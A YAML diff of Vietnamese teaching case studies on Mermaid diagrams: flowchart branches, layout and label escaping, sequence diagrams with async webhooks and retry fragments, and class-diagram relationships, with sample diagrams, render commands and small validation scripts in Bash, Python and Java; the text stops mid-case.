@@ -1,0 +1,1302 @@
+caseStudy:
+  - groupID: 1
+    groupName: "Flowchart, Bố cục và Cú pháp Nhãn Mermaid"
+    cases:
+      - index: 0
+        situation: "Một nhóm Java mô tả luồng tạo đơn hàng bằng sơ đồ Mermaid trong README, nhưng nhánh thanh toán thất bại lại nối về bước 'đã giao hàng' khiến người mới hiểu sai thứ tự xử lý. Đội phát triển cần đối chiếu các quyết định trong flowchart với hành vi hệ thống và xác định những nhánh thành công, thất bại phải được biểu diễn rõ."
+        resolve: "Đối chiếu trực tiếp sơ đồ với state machine và logic xử lý thanh toán trong mã nguồn để sửa cạnh chuyển tiếp từ nút quyết định {Thanh toán thành công?}: chỉ nối nhánh -->|Thành công| tới bước đóng gói/giao hàng, còn nhánh -->|Thất bại| phải dẫn về trạng thái hủy đơn, hoàn giữ tồn kho hoặc chờ thanh toán lại. Biểu diễn rõ mọi điểm rẽ nhánh bằng hình thoi {...} và yêu cầu gắn nhãn điều kiện tường minh trên tất cả các cạnh đi ra từ nút quyết định trong quy trình review PR. Điều kiện áp dụng là phải kiểm tra đầy đủ cả nhánh lỗi và timeout chứ không chỉ vẽ luồng thành công."
+        knowledge: "Flowchart mô tả luồng điều khiển dưới dạng đồ thị có hướng, trong đó nút quyết định ({condition}) đại diện cho các nhánh loại trừ lẫn nhau tại thời điểm rẽ luồng. Khi cạnh nối sai trạng thái đích hoặc thiếu nhãn điều kiện (-->|Thành công| / -->|Thất bại|), sơ đồ truyền đạt sai bất biến nghiệp vụ và khiến kỹ sư mới hiểu nhầm quy trình xử lý lỗi."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Sơ đồ trong README được vẽ vội theo trí nhớ mà không đối chiếu với logic chuyển trạng thái trong code Java, dẫn tới cạnh rẽ nhánh nối sai đích và thiếu nhãn điều kiện loại trừ lẫn nhau.
+          - **Phản ví dụ gây hiểu sai bất biến nghiệp vụ:**
+            ```mermaid
+            flowchart TD
+                Pay[Xử lý thanh toán] --> Ship[Đã giao hàng]
+            ```
+            Hoặc từ nút `{Thanh toán?}` nối thẳng cả hai nhánh về `Ship` hoặc không ghi nhãn `Thành công` / `Thất bại` / `Timeout`, khiến kỹ sư mới viết code cho phép giao hàng khi thanh toán thất bại.
+
+          ### 2. Hiện vật thực hành: Sơ đồ `flowchart TD` Chuẩn hóa & Checklist Đối chiếu Mã nguồn
+          Thay thế sơ đồ cũ trong README bằng sơ đồ đầy đủ nhánh thành công, thất bại và timeout khớp 1-1 với state machine trong code:
+
+          ```mermaid
+          flowchart TD
+              Start(["Nhận yêu cầu tạo đơn"]) --> Reserve["Giữ tồn kho tạm (RESERVED)"]
+              Reserve --> PayCheck{"Thanh toán thành công?"}
+              PayCheck -->|"Thành công"| Pack["Đóng gói (PACKED)"]
+              Pack --> Ship(["Đã giao hàng (SHIPPED)"])
+              PayCheck -->|"Thất bại"| Release["Hoàn giữ tồn kho"]
+              Release --> Cancel(["Hủy đơn (CANCELLED)"])
+              PayCheck -->|"Timeout / Chờ xác nhận"| Pending["Chờ thanh toán lại (PENDING_PAYMENT)"]
+              Pending -->|"Hết hạn 15 phút"| Release
+          ```
+
+          | Điểm kiểm tra PR Review Flowchart | Yêu cầu bắt buộc |
+          | :--- | :--- |
+          | Mọi nút quyết định `{...}` | Có tối thiểu 2 cạnh ra với nhãn điều kiện loại trừ rõ ràng |
+          | Nhánh thất bại & Timeout | Dẫn về hoàn giữ tài nguyên / hủy đơn / chờ thử lại, **không bao giờ nối vào luồng giao hàng** |
+          | Đối chiếu mã nguồn | Khớp với enum/switch chuyển trạng thái trong `OrderPaymentService.java` |
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng render & cú pháp Mermaid:**
+            ```bash
+            npx -y @mermaid-js/mermaid-cli -i docs/order-flow.mmd -o build/order-flow.svg
+            ```
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Nếu đơn hàng thanh toán khi nhận hàng (`COD`), luồng không đi qua cổng thanh toán trực tuyến trước khi đóng gói — hãy bổ sung thêm nút quyết định `{"Phương thức thanh toán?"}` tách nhánh `COD` và `Online` trước `PayCheck`.
+            - *Biên 2:* Khi bước `Hoàn giữ tồn kho` bị lỗi mạng tạm thời, bổ sung nhánh thử lại/đẩy vào hàng đợi bù (compensation queue) để tránh rò rỉ tồn kho bị khóa vĩnh viễn.
+        readmeRelated: {anchorList: []}
+      - index: 1
+        situation: "Một tài liệu hướng dẫn xử lý yêu cầu hỗ trợ dùng flowchart Mermaid với hàng chục nút cùng một dòng và các mũi tên cắt nhau; người đọc không xác định được điểm bắt đầu và bước chuyển cấp. Nhóm cần đánh giá chiều bố cục, cách đặt nhãn và việc chia nhỏ luồng để sơ đồ có thể đọc được trên màn hình hẹp."
+        resolve: "Chuyển hướng đồ thị từ ngang (flowchart LR) sang dọc (flowchart TD) để tận dụng cuộn dọc trên màn hình hẹp hoặc khung README, gom các bước theo giai đoạn xử lý vào từng khối subgraph đặt tên rõ ràng và rút gọn nhãn nút về cụm động-danh từ ngắn (đẩy giải thích dài sang bảng chú thích bên dưới). Nếu tổng số bước vẫn vượt quá 12-15 nút với nhiều nhánh chéo, tách sơ đồ thành luồng tổng quan cấp 1 và các sơ đồ nhánh chi tiết. Điều kiện áp dụng là xác định rõ nút khởi đầu để người đọc theo dõi tuần tự từ trên xuống dưới."
+        knowledge: "Mermaid sử dụng thuật toán dàn trang đồ thị tự động (như Dagre hoặc ELK); khi nhồi hàng chục nút và cạnh rẽ nhánh vào một sơ đồ phẳng theo hướng LR, chiều rộng SVG tăng mạnh và các đường nối buộc phải cắt chéo nhau. Sử dụng hướng TD, nhóm subgraph và phân cấp sơ đồ giúp giảm giao cắt cạnh và giữ khả năng đọc tốt trên nhiều kích thước màn hình."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Dùng `flowchart LR` (trái-sang-phải) cho quy trình nhiều bước kèm nhãn văn xuôi dài và không phân nhóm `subgraph`, khiến Dagre layout kéo dãn chiều ngang vượt khung GitHub README và tạo nhiều cạnh cắt chéo.
+          - **Phản ví dụ gây khó đọc trên màn hình hẹp:**
+            - 18 nút nối ngang từ trái sang phải khiến font chữ khi thu vừa khung 800px bị co nhỏ còn 4–5px không đọc nổi, hoặc phải cuộn ngang liên tục mới thấy điểm kết thúc.
+
+          ### 2. Hiện vật thực hành: Sơ đồ `flowchart TD` Chia Pha bằng `subgraph` & Bảng Chú giải
+          Chuyển sang hướng dọc `flowchart TD`, rút gọn nhãn nút theo mẫu Động từ + Danh từ, gom nhóm bằng `subgraph`, và tách chi tiết sang tài liệu nhánh nếu vượt > 12–15 nút:
+
+          ```mermaid
+          flowchart TD
+              Start(["Tiếp nhận ticket mới"]) --> Classify
+
+              subgraph Triage["Giai đoạn 1: Phân loại (Triage)"]
+                  Classify["Phân loại mức độ"] --> IsUrgent{"Sự cố P1?"}
+              end
+
+              IsUrgent -->|"Có"| Escalate["Điều phối L2 xử lý khẩn"]
+              IsUrgent -->|"Không"| Queue["Xếp hàng đợi chuẩn"]
+
+              subgraph Resolution["Giai đoạn 2: Xử lý & Đóng"]
+                  Escalate --> Fix["Khắc phục & Xác minh"]
+                  Queue --> Fix
+                  Fix --> Close(["Đóng ticket & Gửi báo cáo"])
+              end
+          ```
+
+          | Mã nút / Giai đoạn | Mô tả chi tiết nghiệp vụ (Tách khỏi nhãn sơ đồ) | Tài liệu nhánh chi tiết |
+          | :--- | :--- | :--- |
+          | `Triage` | Phân tách P1/P2/P3 theo SLA trong 15 phút đầu | [Xem quy trình phân loại chi tiết](triage-detail.md) |
+          | `Escalate` | Kích hoạt trực chiến L2/L3 khi hệ thống gián đoạn diện rộng | [Xem runbook L2/L3](escalation-runbook.md) |
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng kích thước & độ đọc SVG đầu ra:**
+            ```bash
+            npx -y @mermaid-js/mermaid-cli -i docs/support-flow.mmd -o build/support-flow.svg
+            # Kiểm tra trực quan trên khung xem rộng ~800px (kích thước README chuẩn) không cần cuộn ngang
+            ```
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Khi một luồng có 25 bước không thể gộp ngắn hơn, hãy giữ sơ đồ cấp 1 chỉ có 5–6 khối quy trình chính (như `Triage -> Xử lý -> Nghiệm thu -> Đóng`) và vẽ riêng sơ đồ cấp 2 cho từng khối.
+            - *Biên 2:* Khi cần nối cạnh từ bên ngoài vào một nút cụ thể bên trong `subgraph`, luôn nối tới `nodeId` bên trong (như `Start --> Classify`) thay vì nối trực tiếp vào tên `subgraph` nếu phiên bản renderer cũ chưa hỗ trợ nối cạnh vào subgraph ổn định.
+        readmeRelated: {anchorList: []}
+      - index: 2
+        situation: "Một nhóm ghi nhãn nút Mermaid bằng chuỗi có dấu ngoặc, dấu nháy kép và ký tự đặc biệt từ tên API; sơ đồ hiển thị trên máy tác giả nhưng báo lỗi parse khi renderer của hệ thống tài liệu chạy. Người học cần phân tích các trường hợp cú pháp nhãn và cách xác minh khả năng render khi nội dung có ký tự cần xử lý."
+        resolve: "Bao bọc toàn bộ chuỗi nhãn chứa ký tự đặc biệt ((), [], {}, /, :) trong dấu ngoặc kép \"...\" (ví dụ nodeId[\"GET /orders/{id} (v2)\"]), đồng thời thay thế dấu nháy kép bên trong nội dung nhãn bằng thực thể ký tự được Mermaid hỗ trợ (như #quot;) hoặc diễn đạt lại tránh ký tự đóng mở khung thô. Thiết lập bước kiểm tra parse tự động trong CI bằng đúng phiên bản renderer đích (hoặc mermaid-cli) thay vì chỉ tin vào trình xem preview trên máy cá nhân tác giả."
+        knowledge: "Trong cú pháp flowchart Mermaid, các ký tự (), [], {} và \"\" vừa đóng vai trò định nghĩa hình dạng nút vừa có thể xuất hiện trong nội dung nhãn API. Nếu chuỗi nhãn không được đặt trong cặp dấu ngoặc kép hoặc chứa ký tự đặc biệt chưa thoát (escape), bộ phân tích cú pháp của các phiên bản renderer chặt chẽ hơn sẽ hiểu nhầm ranh giới nút và ném lỗi parse."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Viết thẳng các ký tự cú pháp hình khối (`()`, `[]`, `{}`) hoặc dấu `"` vào bên trong nhãn không bọc ngoặc kép, khiến parser của Mermaid hiểu nhầm dấu `(` hoặc `{` là kết thúc/thay đổi hình dạng nút.
+          - **Phản ví dụ gây lỗi Syntax Error:**
+            ```text
+            flowchart TD
+                A[GET /orders/{id} (v2)] --> B[Check "status" == ok]
+            ```
+            Ở `A`, cặp `[` mở ra nhưng gặp `{id}` và `(v2)` bên trong làm gãy token; ở `B`, dấu `"` thô không được bọc/escape làm vỡ chuỗi nhãn.
+
+          ### 2. Hiện vật thực hành: Chuẩn Hóa Nhãn Ký tự Đặc biệt & Script CI Kiểm tra Parse
+          Bọc mọi nhãn có ký tự đặc biệt trong `"..."` và thay dấu nháy kép nội tại bằng `#quot;`, kết hợp kiểm tra bằng `mermaid-cli` trên CI:
+
+          ```mermaid
+          flowchart TD
+              GetOrder["GET /orders/{id} (v2)"] --> CheckStatus{"Trạng thái #quot;PAID#quot;?"}
+              CheckStatus -->|"Đúng"| ReturnDto["Trả OrderDTO [JSON]"]
+              CheckStatus -->|"Sai"| Err404["Trả 404 (Not Found)"]
+          ```
+
+          ```bash
+          #!/usr/bin/env bash
+          # scripts/verify-mermaid-parse.sh (Chạy bằng đúng phiên bản mermaid-cli mục tiêu)
+          set -euo pipefail
+          mkdir -p /tmp/mermaid-check
+          # Tách và render thử tất cả tệp .mmd (hoặc khối mermaid trong .md)
+          for f in docs/diagrams/*.mmd; do
+            npx --yes @mermaid-js/mermaid-cli@10.9.1 -i "$f" -o "/tmp/mermaid-check/$(basename "$f").svg"
+          done
+          echo "PASS: All Mermaid diagrams parsed cleanly."
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng:**
+            ```bash
+            bash scripts/verify-mermaid-parse.sh
+            ```
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Trong flowchart Mermaid, nếu đặt ID nút là chữ `end` viết thường (ví dụ `A --> end`), parser sẽ hiểu nhầm là từ khóa kết thúc `subgraph` và báo lỗi! Luôn viết hoa `End` hoặc đặt ID có tiền tố `endNode["End"]`.
+            - *Biên 2:* Nếu nhãn cạnh trên mũi tên chứa ký tự đặc biệt (như `-->|"status == #quot;OK#quot;"|`), luôn bọc phần chữ trong dấu ngoặc kép `"..."` bên trong cặp `|...|`.
+        readmeRelated: {anchorList: []}
+  - groupID: 2
+    groupName: "Sequence Diagram và Mô tả Tương tác"
+    cases:
+      - index: 0
+        situation: "Một ứng dụng thanh toán có REST controller gọi gateway ngoài và nhận webhook sau vài phút; sequence diagram đang vẽ mọi lời gọi là đồng bộ và cho thấy controller chờ đến khi webhook trả về. Đội cần xác định cách biểu diễn đúng các message bất đồng bộ và thời điểm phản hồi để người đọc không hiểu sai vòng đời request."
+        resolve: "Tách rõ hai pha tương tác độc lập trong sequenceDiagram: ở pha khởi tạo, controller gọi gateway (->>), nhận phản hồi xác nhận tiếp nhận tức thì (-->> dạng 202 Accepted hoặc trạng thái PENDING), trả kết quả về client và kết thúc thanh kích hoạt (deactivate) của controller; ở pha sau đó vài phút, dùng ghi chú phân cách thời gian (Note over Client,Gateway: Sau vài phút...) và mũi tên bất đồng bộ (-)) hoặc luồng callback mới từ Gateway tới WebhookController để tách hẳn khỏi vòng đời HTTP request ban đầu. Điều kiện áp dụng là không kéo dài thanh activation xuyên qua ranh giới hai phiên xử lý bất đồng bộ."
+        knowledge: "Sequence diagram biểu diễn tiến trình thời gian từ trên xuống dưới và thời gian giữ tài nguyên xử lý thông qua thanh kích hoạt (activate/deactivate). Việc gộp lời gọi đồng bộ ban đầu và callback webhook diễn ra sau vài phút vào cùng một khối kích hoạt liên tục khiến người đọc hiểu nhầm rằng thread controller bị block chờ suốt thời gian đó."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Kéo dài thanh kích hoạt (`activate OrderCtrl` ... `deactivate OrderCtrl`) xuyên suốt từ lúc khách hàng bấm thanh toán đến khi webhook trả về sau vài phút, khiến người đọc hiểu nhầm thread HTTP của Controller bị treo chờ đồng bộ.
+          - **Phản ví dụ gây hiểu nhầm vòng đời request:**
+            - Vẽ `Client ->> OrderCtrl` (`activate`), `OrderCtrl ->> Gateway`, rồi 3 phút sau mới `Gateway -->> OrderCtrl` và `OrderCtrl -->> Client` (`deactivate`). Trong thực tế HTTP thread đã giải phóng ngay sau khi trả `202 Accepted` / `PENDING`.
+
+          ### 2. Hiện vật thực hành: `sequenceDiagram` Tách 2 Pha Đồng bộ & Bất đồng bộ Webhook
+          Tách rõ thanh `activate/deactivate` của pha 1 (HTTP khởi tạo) và pha 2 (Webhook bất đồng bộ sau vài phút):
+
+          ```mermaid
+          sequenceDiagram
+              participant Client as Web/Mobile Client
+              participant OrderCtrl as OrderController
+              participant Gateway as Payment Gateway
+              participant WebhookCtrl as WebhookController
+
+              %% Pha 1: Khởi tạo đồng bộ — trả kết quả tức thì và giải phóng thread
+              Client->>+OrderCtrl: POST /orders/pay
+              OrderCtrl->>+Gateway: POST /payments (create intent)
+              Gateway-->>-OrderCtrl: 202 Accepted (PENDING)
+              OrderCtrl-->>-Client: 202 Accepted (status=PENDING)
+
+              Note over Client,WebhookCtrl: Sau 2–5 phút khi người dùng xác nhận thanh toán...
+
+              %% Pha 2: Callback bất đồng bộ độc lập
+              Gateway-)+WebhookCtrl: POST /webhooks/payment (PAID)
+              WebhookCtrl-->>-Gateway: 200 OK (ACK)
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Tiêu chí kiểm chứng Review Sơ đồ:**
+            1. Xác nhận `OrderController` có cặp `+`/`-` (`activate`/`deactivate`) đóng lại ngay tại `202 Accepted` trước ghi chú phân cách thời gian.
+            2. Dùng mũi tên bất đồng bộ (`-)`) cho sự kiện webhook và tách `WebhookController` rõ ràng khỏi `OrderController`.
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Trong lúc chờ webhook ở khoảng trống 2–5 phút, người dùng có thể chủ động gọi polling `GET /orders/{id}` để kiểm tra trạng thái. Hãy thêm khối `loop Mỗi 5 giây cho tới khi != PENDING` ở giữa Pha 1 và Pha 2 nếu hệ thống hỗ trợ cơ chế polling dự phòng.
+            - *Biên 2:* Webhook từ Gateway có thể gửi trùng lặp 2 lần cùng sự kiện `PAID` — bổ sung `Note right of WebhookCtrl: Kiểm tra idempotencyKey` trong thanh kích hoạt của `WebhookController`.
+        readmeRelated: {anchorList: []}
+      - index: 1
+        situation: "Một tài liệu mô tả quy trình đặt vé bằng sequence diagram gồm khách hàng, web app, service và database, nhưng tên participant được thay đổi ở các đoạn khác nhau nên trông như có hai dịch vụ thanh toán. Người học cần đánh giá danh tính participant và tính nhất quán giữa các tương tác trong cùng một luồng."
+        resolve: "Khai báo tập trung toàn bộ danh sách thực thể ở đầu khối sequenceDiagram bằng định danh kỹ thuật ngắn cố định kèm alias hiển thị thống nhất qua từ khóa as (ví dụ participant PaySvc as Payment Service), và quy định chỉ dùng đúng định danh PaySvc trong mọi dòng tương tác bên dưới. Khi review PR tài liệu, kiểm tra số lượng cột đường sống (lifeline) hiển thị ở đầu sơ đồ để phát hiện ngay cột trùng lặp phát sinh do gõ sai tên hoặc đổi cách viết giữa chừng."
+        knowledge: "Trong Mermaid sequenceDiagram, mỗi tên participant mới xuất hiện ở phần thân mũi tên mà không trùng với các định danh đã khai báo trước đó sẽ tự động sinh thêm một cột lifeline mới. Khai báo cố định các participant kèm alias (participant id as Label) giúp khóa chặt danh tính duy nhất cho từng dịch vụ và kiểm soát đúng thứ tự cột."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Không khai báo khối `participant` cố định ở đầu sơ đồ, dẫn đến ở trên viết `WebApp ->> PaymentService: ...` còn ở dưới lại gõ `Payment Service` (có dấu cách) hoặc `PaySvc`, làm Mermaid tự sinh thêm cột lifeline thứ hai.
+          - **Phản ví dụ sinh cột ma (Duplicate Lifeline):**
+            ```text
+            sequenceDiagram
+                WebApp->>PaymentService: Charge
+                PaymentService-->>WebApp: OK
+                WebApp->>PaySvc: Refund   %% Mermaid tạo thêm cột PaySvc riêng biệt!
+            ```
+
+          ### 2. Hiện vật thực hành: Khai báo `participant ... as ...` Tập trung & Script Kiểm tra Lifeline
+          Chốt danh sách định danh ở đầu sơ đồ bằng `participant <ID> as <Display Name>` và kiểm tra tự động không có participant vô danh xuất hiện ở thân:
+
+          ```mermaid
+          sequenceDiagram
+              actor Customer as Khách hàng
+              participant WebApp as Web App
+              participant TicketSvc as Ticket Service
+              participant PaySvc as Payment Service
+              participant DB as Booking DB
+
+              Customer->>WebApp: Chọn ghế & Thanh toán
+              WebApp->>TicketSvc: POST /bookings
+              TicketSvc->>PaySvc: POST /charges
+              PaySvc-->>TicketSvc: 200 PAID
+              TicketSvc->>DB: UPDATE booking SET status='CONFIRMED'
+              DB-->>TicketSvc: OK
+              TicketSvc-->>WebApp: 200 Confirmed
+              WebApp-->>Customer: Hiển thị vé điện tử
+          ```
+
+          ```python
+          # scripts/check_sequence_participants.py (Kiểm tra mọi ID trong mũi tên đều đã khai báo ở đầu)
+          import re, sys
+
+          lines = open(sys.argv[1], encoding="utf-8").read().splitlines()
+          declared = set()
+          for ln in lines:
+              if m := re.match(r"^\s*(?:participant|actor)\s+(\w+)", ln):
+                  declared.add(m.group(1))
+              elif m := re.match(r"^\s*(\w+)\s*--?>>?[+-]?\s*(\w+)\s*:", ln):
+                  for p in m.groups():
+                      assert p in declared, f"Undeclared participant '{p}'! Declare it at top."
+          print("PASS: All sequence participants match header declarations:", sorted(declared))
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng:**
+            ```bash
+            python3 scripts/check_sequence_participants.py docs/diagrams/booking-seq.mmd
+            npx -y @mermaid-js/mermaid-cli -i docs/diagrams/booking-seq.mmd -o build/booking-seq.svg
+            ```
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Khi một tài liệu dài có 2 sơ đồ khác nhau cho cùng hệ thống, thống nhất dùng đúng một bộ mã `ID` (`WebApp`, `TicketSvc`, `PaySvc`) xuyên suốt mọi file `.mmd` để người đọc không phải học lại tên viết tắt.
+            - *Biên 2:* Sử dụng `autonumber` ở dòng đầu `sequenceDiagram` để đánh số thứ tự các bước 1, 2, 3... giúp thảo luận trong review PR dễ tham chiếu chính xác bước nào bị sai.
+        readmeRelated: {anchorList: []}
+      - index: 2
+        situation: "Một nhóm vẽ sequence diagram cho chức năng gửi thông báo có các nhánh gửi thành công, timeout và retry; tất cả nằm trong chuỗi thông điệp tuyến tính không có điều kiện, khiến reviewer cho rằng hệ thống luôn gửi ba lần. Đội cần phân tích cách biểu diễn nhánh điều kiện và vòng lặp trong sơ đồ tương tác."
+        resolve: "Tái cấu trúc chuỗi thông điệp bằng các khung kết hợp (combined fragments) chuẩn của Mermaid sequenceDiagram: bao bọc cơ chế thử lại trong khối loop Tối đa 3 lần khi lỗi tạm thời hoặc timeout, kết hợp khối alt Thành công / else Timeout / else Lỗi vĩnh viễn (hoặc opt khi có bước xử lý tùy chọn như cảnh báo). Ghi rõ điều kiện thoát vòng lặp khi nhận phản hồi thành công ở lần thử đầu để người đọc không hiểu nhầm hệ thống luôn thực thi đủ ba lần gửi."
+        knowledge: "Theo mặc định, các mũi tên trong sequence diagram được hiểu là thực thi tuần tự và vô điều kiện từ trên xuống. Để mô tả rẽ nhánh loại trừ, tùy chọn hay lặp có điều kiện trong giao thức tương tác, Mermaid cung cấp các khối cấu trúc alt/else, opt, loop và par giúp biểu diễn chính xác ngữ nghĩa điều khiển."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Vẽ nối tiếp 3 mũi tên `NotifySvc ->> Provider: Send` liên tiếp nhau theo đường thẳng mà không dùng các khung điều khiển (`loop`, `alt`/`else`, `opt`), khiến người đọc hiểu hệ thống lúc nào cũng gửi thông báo 3 lần bất kể lần đầu thành công hay thất bại.
+          - **Phản ví dụ tuyến tính gây hiểu sai:**
+            - Không phân biệt được khi nào thì thoát vòng lặp (200 OK), khi nào retry (Timeout / 503), và khi nào dừng ngay không retry (400 Invalid Email).
+
+          ### 2. Hiện vật thực hành: `sequenceDiagram` với Combined Fragments (`loop`, `alt/else`, `opt`)
+          Sử dụng các khối cấu trúc điều khiển chuẩn để mô tả chính xác điều kiện lặp và thoát:
+
+          ```mermaid
+          sequenceDiagram
+              participant OrderSvc as Order Service
+              participant NotifySvc as Notification Worker
+              participant Provider as Email/SMS Provider
+              participant AlertOps as Alerting Channel
+
+              OrderSvc-)+NotifySvc: Sự kiện OrderPaid
+              loop Tối đa 3 lần (thoát ngay khi nhận 200 OK hoặc lỗi 4xx)
+                  NotifySvc->>Provider: POST /send (timeout 3s)
+                  alt Gửi thành công (200 OK)
+                      Provider-->>NotifySvc: 200 OK (Delivered)
+                      Note right of NotifySvc: Đánh dấu SENT và thoát loop
+                  else Timeout hoặc lỗi tạm thời (503/429)
+                      Provider-->>NotifySvc: Timeout / 503
+                      Note right of NotifySvc: Chờ exponential backoff rồi thử lại
+                  else Lỗi vĩnh viễn (400 Invalid Address)
+                      Provider-->>NotifySvc: 400 Bad Request
+                      Note right of NotifySvc: Dừng retry ngay, chuyển FAILED
+                  end
+              end
+
+              opt Nếu vẫn thất bại sau 3 lần thử
+                  NotifySvc-)AlertOps: Ghi Dead-Letter Queue & Bắn cảnh báo
+              end
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng render & đối chiếu logic:**
+            ```bash
+            npx -y @mermaid-js/mermaid-cli -i docs/diagrams/notify-retry.mmd -o build/notify-retry.svg
+            ```
+            Kiểm tra cặp từ khóa `loop ... end`, `alt ... else ... end`, `opt ... end` đều đóng mở cân đối và mỗi nhánh `else` mô tả rõ điều kiện rẽ nhánh loại trừ.
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Nếu hệ thống gửi đồng thời cả Email và Push Notification song song chứ không chờ nhau, hãy bọc hai nhánh gọi đó trong khối `par Gửi Email ... and Gửi Push ... end`.
+            - *Biên 2:* Khi retry trên mạng chậm, bổ sung `X-Idempotency-Key` vào nhãn `NotifySvc->>Provider: POST /send (Idempotency-Key)` để thể hiện cách chống gửi trùng thông báo nếu lần 1 đã gửi thành công nhưng phản hồi bị timeout.
+        readmeRelated: {anchorList: []}
+  - groupID: 3
+    groupName: "Class Diagram và ER Diagram cho Thiết kế Dữ liệu"
+    cases:
+      - index: 0
+        situation: "Một lớp Order trong sơ đồ class Mermaid được nối với OrderLine bằng quan hệ kế thừa dù mã Java thể hiện Order chứa danh sách các dòng hàng; người đọc bắt đầu thiết kế lại API theo mô hình sai. Nhóm cần phân biệt association, aggregation, composition và generalization khi chuyển quan hệ từ mã sang class diagram."
+        resolve: "Sửa lại đường nối giữa Order và OrderLine trong classDiagram từ ký hiệu kế thừa (<|--) sang quan hệ hợp thành composition (Order \"1\" *-- \"1..*\" OrderLine : contains) đúng với vòng đời Order sở hữu danh sách OrderLine trong mã Java. Đồng thời chuẩn hóa bảng đối chiếu ký hiệu khi chuyển từ mã Java sang Mermaid: dùng generalization (<|--) chỉ cho extends, realization (..|>) cho implements, composition (*--) khi phần tử con phụ thuộc hoàn toàn vòng đời cha, aggregation (o--) khi chia sẻ tham chiếu lỏng, và association (-->) cho liên kết ngang hàng."
+        knowledge: "Trong UML và Mermaid classDiagram, mỗi đầu mũi tên mang ngữ nghĩa thiết kế khác biệt hoàn toàn: <|— biểu diễn quan hệ 'is-a' (kế thừa), *— biểu diễn 'owns/part-of' gắn chặt vòng đời (composition), o— biểu diễn 'has-a' tách rời vòng đời (aggregation), còn —/--> là liên kết tham chiếu (association). Vẽ nhầm kế thừa gây hiểu sai cấu trúc phân cấp lớp và thiết kế API."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Nhầm lẫn giữa quan hệ kế thừa (`is-a`: `OrderLine extends Order`) và quan hệ hợp thành (`owns/part-of`: `Order` sở hữu `List<OrderLine>`), nên dùng sai mũi tên `<|--` trong Mermaid `classDiagram`.
+          - **Phản ví dụ gây thiết kế sai API:**
+            ```text
+            classDiagram
+                Order <|-- OrderLine   %% SAI: Nghĩa là OrderLine là một loại Order!
+            ```
+            Đọc sơ đồ sai khiến kỹ sư thiết kế endpoint thừa kế thuộc tính sai lệch thay vì mô hình đơn hàng chứa nhiều dòng sản phẩm.
+
+          ### 2. Hiện vật thực hành: `classDiagram` Chuẩn Composition + Bảng Đối chiếu Java -> Mermaid + Mã Java Khớp 1-1
+          Sửa sơ đồ dùng `*--` (composition) kèm bội số `"1"` và `"1..*"`, đối chiếu trực tiếp với lớp Java:
+
+          ```mermaid
+          classDiagram
+              class Order {
+                  -String orderId
+                  -List~OrderLine~ lines
+                  +addLine(sku, qty) void
+                  +totalAmount() long
+              }
+              class OrderLine {
+                  -String sku
+                  -int quantity
+                  -long unitPrice
+                  +lineTotal() long
+              }
+              Order "1" *-- "1..*" OrderLine : contains
+          ```
+
+          | Quan hệ Java | Ngữ nghĩa UML | Ký hiệu Mermaid `classDiagram` | Ví dụ thực tế |
+          | :--- | :--- | :--- | :--- |
+          | `class B extends A` | Generalization (`is-a`) | `A <|-- B` | `CardPayment` kế thừa `Payment` |
+          | `class B implements A` | Realization | `A <|.. B` (hoặc `B ..|> A`) | `JpaOrderRepo ..|> OrderRepo` |
+          | Cha tạo và hủy phần tử con cùng vòng đời | **Composition** (`owns`) | `Order "1" *-- "1..*" OrderLine` | Xóa `Order` thì `OrderLine` mất theo |
+          | Tham chiếu đối tượng tồn tại độc lập | **Aggregation** (`has-a`) | `Department "1" o-- "*" Employee` | Giải thể phòng, nhân viên vẫn tồn tại |
+          | Sử dụng/tham chiếu ngang hàng | Association / Dependency | `A --> B` / `A ..> B` | `Order` tham chiếu `Customer` |
+
+          ```java
+          import java.util.ArrayList;
+          import java.util.Collections;
+          import java.util.List;
+
+          public class OrderCompositionDemo {
+              public record OrderLine(String sku, int quantity, long unitPrice) {
+                  long lineTotal() { return quantity * unitPrice; }
+              }
+
+              public static class Order {
+                  private final String orderId;
+                  private final List<OrderLine> lines = new ArrayList<>();
+                  public Order(String orderId) { this.orderId = orderId; }
+                  public void addLine(String sku, int qty, long price) { lines.add(new OrderLine(sku, qty, price)); }
+                  public List<OrderLine> lines() { return Collections.unmodifiableList(lines); }
+                  public long totalAmount() { return lines.stream().mapToLong(OrderLine::lineTotal).sum(); }
+              }
+
+              public static void main(String[] args) {
+                  var order = new Order("ORD-01");
+                  order.addLine("SKU-A", 2, 50_000L);
+                  if (order.totalAmount() != 100_000L || order.lines().size() != 1) {
+                      throw new AssertionError("Composition invariant broken");
+                  }
+                  System.out.println("PASS: Order composition total=" + order.totalAmount());
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng:**
+            ```bash
+            javac OrderCompositionDemo.java && java OrderCompositionDemo
+            npx -y @mermaid-js/mermaid-cli -i docs/diagrams/order-class.mmd -o build/order-class.svg
+            ```
+          - **Case biên tự thực hành:**
